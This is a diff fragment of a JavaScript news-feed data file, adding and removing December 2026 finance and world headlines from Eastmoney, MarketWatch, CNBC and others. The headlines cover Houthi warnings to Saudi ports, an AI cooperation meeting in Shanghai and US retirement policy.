+     "zh": "从风险溢价驱动回归企业盈利能力 专家：中国资产离岸定价逻辑有望重构"
+    },
+    {
+     "title": "也门胡塞武装对沙特吉达港等地发出袭击警告",
+     "link": "https://finance.eastmoney.com/news/1351,202612203959793230.html",
+     "pubDate": "Sun, 20 Dec 2026 05:03:55 +0800",
+     "summary": "当地时间19日晚，也门胡塞武装发表声明称，沙特吉达港以及沙特在红海沿岸的所有 港口 都将成为胡塞武装的打击目标，以回应沙特方面对也门拉斯伊萨港的袭击。 声明警告上述 港口 的工作人员、雇员以及附近人员立即撤离，并远离相关区域。同时，呼吁所有 航运 公司立即将船舶撤出上述 港口 。 沙特阿拉伯主导的多国联军发言人图尔基·马利基19日晚称，联军打击了也门胡塞武装控制的也门拉斯伊萨港，并对三艘“向该港口走私关键资源”的船只采取了行动。马利基说，胡塞武装走私物资以支持其军事行动。上述三艘船只违反了“联合国核查和检查机制”，未经许可进入并停留在也门领海内。 2014年，胡塞武装夺取萨那，也门政府被迫迁至",
+     "source": "东方财富股票",
+     "zh": "也门胡塞武装对沙特吉达港等地发出袭击警告"
+    },
+    {
+     "title": "这些国家来到上海 寻找AI时代的合作伙伴",
+     "link": "https://finance.eastmoney.com/news/1959,202612193959787630.html",
+     "pubDate": "Sun, 20 Dec 2026 04:43:08 +0800",
+     "summary": "这趟上海之行，巴基斯坦国务部长兼虚拟资产监管局主席比拉尔·本·萨基布（Bilal Bin Saqib）已经同五六个国家的代表交换了名片。一番交谈下来，他发现，尽管各国发展 人工智能 的家底不尽相同，大家的心愿却颇为相似—— 都希望拥有自己的算力、自己的大模型，用自家语言使用AI 。 12月19日下午，世界 人工智能 合作组织理事会全体会议在沪召开，与会嘉宾在交流 摄影：陶磊 12月19日，世界 人工智能 合作组织（WAICO）理事会全体会议在上海举行，创始成员国及相关国际组织代表等300多人出席。会场内外， “合作”是各国代表口中的高频词 。 世界人工智能合作组织理事会全体会议开始前，与会嘉宾",
+     "source": "东方财富股票",
+     "zh": "这些国家来到上海 寻找AI时代的合作伙伴"
     },
     {
      "title": "美法官要求退还“非法”进口关税 或超300亿美元",
@@ -2298,44 +2354,12 @@ window.INDUSTRY_DATA = {
      "zh": "Why cybersecurity stocks are a ‘contra-AI trade’ built to win in almost any scenario, according to BofA"
     },
     {
-     "title": "My brother is broke. My parents are selling him their $850,000 house at a discount. Am I selfish to object?",
-     "link": "https://www.marketwatch.com/story/my-brother-is-broke-my-parents-are-selling-him-their-850-000-house-at-a-discount-am-i-selfish-to-object-463404b8?mod=mw_rss_topstories",
-     "pubDate": "Sat, 19 Dec 2026 19:31:00 GMT",
-     "summary": "“My father has diabetes, my mother has arthritis, and neither has long-term-care insurance.”",
-     "source": "MarketWatch",
-     "zh": "My brother is broke. My parents are selling him their $850,000 house at a discount. Am I selfish to object?"
-    },
-    {
      "title": "法国总统安全组车辆涉嫌撞死行人",
      "link": "https://finance.eastmoney.com/news/1351,202612203959793158.html",
      "pubDate": "Sun, 20 Dec 2026 03:30:44 +0800",
      "summary": "据法国方面19日消息，一辆载有两名法国总统安全组成员的公务车当地时间18日晚涉嫌在巴黎以西的伊夫林省撞倒一名行人，致其死亡。该省检方已就此展开调查。 （文章来源：央视新闻客户端）",
      "source": "东方财富股票",
      "zh": "法国总统安全组车辆涉嫌撞死行人"
-    },
-    {
-     "title": "中外专家共议具身智能落地“最后一公里”",
-     "link": "https://finance.eastmoney.com/news/1355,202612193959788655.html",
-     "pubDate": "Sun, 20 Dec 2026 03:10:08 +0800",
-     "summary": "“2026北京人形全球生态伙伴大会暨品牌焕新发布”19日在北京举行，中外专家与产业人士围绕具身智能从实验室、赛场走向真实场景的“最后一公里”展开对话。与会专家判断，具身智能模型泛化能力有望在2027年大幅提升，真实场景中的可靠性是落地关键。 2024年图灵奖得主理查德·萨顿(Richard Sutton)在视频致辞中表示，中国在 机器人 硬件创新和大规模制造方面是全球领导者。北京相关生态系统正蓬勃兴起，涌现出许多令人兴奋的项目，如世界人形 机器人 运动会展示了 机器人 惊人的速度和敏捷性。 8月26日，第二届世界 人形机器人 运动会100米决赛在北京国家速滑馆举行。在100米大型组的比赛中，来",
-     "source": "东方财富股票",
-     "zh": "中外专家共议具身智能落地“最后一公里”"
-    },
-    {
-     "title": "儿童手表该做加法还是减法 《儿童手表安全技术要求》明年落地 AI功能受监管",
-     "link": "https://hk.eastmoney.com/news/11362,202612203959791848.html",
-     "pubDate": "Sun, 20 Dec 2026 02:50:07 +0800",
-     "summary": "从打电话、定位，到接入大模型、陪聊教题，儿童手表正衍生出越来越多AI功能。小天才、米兔、华为等品牌，纷纷把AI写进手表的功能菜单。功能越堆越多，家长的分歧也越来越大：有人觉得AI实用，有人则担心孩子沉迷。“不给孩子手机，现在倒好，天天捧着手表玩。” 明年1月1日，首部儿童手表强制性国家标准《儿童手表安全技术要求》和新修订的《广东省未成年人保护条例》将同日实施。一国标、一条例共同释放信号：AI功能不是想加就加，手表的安全底线与课堂边界正在被重新划定。 市场 越来越多儿童手表加入“AI功能” 如今，AI能力已不再是电脑和手机的专属，越来越多儿童手表也加入各色AI功能。今年5月上市的小天才旗舰电话手",
-     "source": "东方财富股票",
-     "zh": "儿童手表该做加法还是减法 《儿童手表安全技术要求》明年落地 AI功能受监管"
-    },
-    {
-     "title": "俄副外长：俄愿在条件成熟时参加下轮俄美乌三方谈判",
-     "link": "https://finance.eastmoney.com/news/1351,202612203959793022.html",
-     "pubDate": "Sun, 20 Dec 2026 02:30:38 +0800",
-     "summary": "当地时间12月19日，俄罗斯外交部官网刊登副外长加卢津接受专访的文章。加卢津表示， 俄方愿意在条件成熟时参加下一轮乌克兰问题俄美 乌三方谈判。 他表示，此类会晤已取得实际成效，尤其是在人道主义方面，但现在讨论会谈时间和地点还为时尚早。 加卢津表示，此前俄美乌三方谈判时，欧洲方面以各种借口试图插手，但未能提出任何建设性建议。加卢津表示，俄方并未拒绝与欧洲对话，也未对整个欧洲关闭大门。 俄副外长：若立陶宛关闭边境俄将立即作出反应 在回答有关俄罗斯与白俄罗斯如何评估立陶宛关闭边境的可能性、加里宁格勒过境运输是否面临现实威胁的相关提问时，加卢津表示，俄方密切关注立陶宛旨在通过阻碍正常货运和客运流来恶化",
-     "source": "东方财富股票",
-     "zh": "俄副外长：俄愿在条件成熟时参加下轮俄美乌三方谈判"
     },
     {
      "title": "Real estate stocks rise alongside broader markets; 2027 may hold positive surprises",
@@ -2378,36 +2402,12 @@ window.INDUSTRY_DATA = {
      "zh": "Battle of the bots: SpaceX's Grok Bot wins early AI agent ranking over Meta's Muse"
     },
     {
-     "title": "FAA looking at greater AI role for air traffic control: report",
-     "link": "https://seekingalpha.com/news/4684844-faa-looking-greater-ai-role-air-traffic-control?utm_source=feed_news_all&utm_medium=referral&feed_item_type=news",
-     "pubDate": "Sat, 19 Dec 2026 10:26:23 -0500",
-     "summary": "",
-     "source": "Seeking Alpha",
-     "zh": "FAA looking at greater AI role for air traffic control: report"
-    },
-    {
-     "title": "Wired headphones and digital cameras are topping wish lists again. Why the ‘retro tech’ comeback is just beginning.",
-     "link": "https://www.marketwatch.com/story/wired-headphones-and-digital-cameras-are-topping-wish-lists-again-why-the-retro-tech-comeback-is-just-beginning-5d2bd736?mod=mw_rss_topstories",
-     "pubDate": "Sat, 19 Dec 2026 15:13:00 GMT",
-     "summary": "78% of Gen Z shoppers want nostalgic, screen-free gifts this holiday. Here’s why we’re returning to retro devices and analog everything.",
-     "source": "MarketWatch",
-     "zh": "Wired headphones and digital cameras are topping wish lists again. Why the ‘retro tech’ comeback is just beginning."
-    },
-    {
      "title": "Congress could take another crack at improving the U.S. retirement savings system via &apos;Secure 3.0.&apos; Here’s what may be on the table",
      "link": "https://www.cnbc.com/2026/12/19/secure-3-retirement-congress-2027.html",
      "pubDate": "Sat, 19 Dec 2026 14:30:01 GMT",
      "summary": "Congress could revisit retirement savings in its next session, with proposals on plan access, auto-IRAs, rollovers and emergency savings, among others.",
      "source": "CNBC",
      "zh": "Congress could take another crack at improving the U.S. retirement savings system via &apos;Secure 3.0.&apos; Here’s what may be on the table"
-    },
-    {
-     "title": "Vance and Rubio pivot away from Trump as 2028 shadow campaign heats up",
-     "link": "https://www.ft.com/content/778fbc8e-fcea-45f4-999a-0cc07f0bd93e?syn-25a6b1a6=1",
-     "pubDate": "Sat, 19 Dec 2026 14:00:00 GMT",
-     "summary": "Vice-president and secretary of state lay groundwork for a potential run while holding key positions in the unpopular administration",
-     "source": "Financial Times",
-     "zh": "Vance and Rubio pivot away from Trump as 2028 shadow campaign heats up"
     },
     {
      "title": "从一吨纸板到一条鱼 银行也关心企业的碳排放",
